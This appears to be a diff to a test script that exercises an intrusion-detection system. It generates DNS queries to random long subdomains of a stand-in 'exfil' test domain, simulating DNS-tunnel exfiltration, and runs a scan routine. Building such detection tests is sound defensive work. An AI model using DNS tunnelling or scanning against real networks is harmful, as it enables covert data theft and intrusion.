@@ -147,7 +147,7 @@ def main() -> None:
         )
         if got.stdout.strip() != "200":
             v.fail(f"the canary request did not complete: {got.stderr.strip()}")
-        tunnel = [f"{secrets.token_hex(20)}.t.exfil.parallelf.test" for _ in range(3)]
+        tunnel = [f"{secrets.token_hex(28)}.t.exfil.parallelf.test" for _ in range(3)]
         client.exec("python3", "-c", dns_query_code(["pf-ng-ids-canary.parallelf.test", *tunnel]))
         client.exec("python3", "-c", scan_code(), check=False)
 
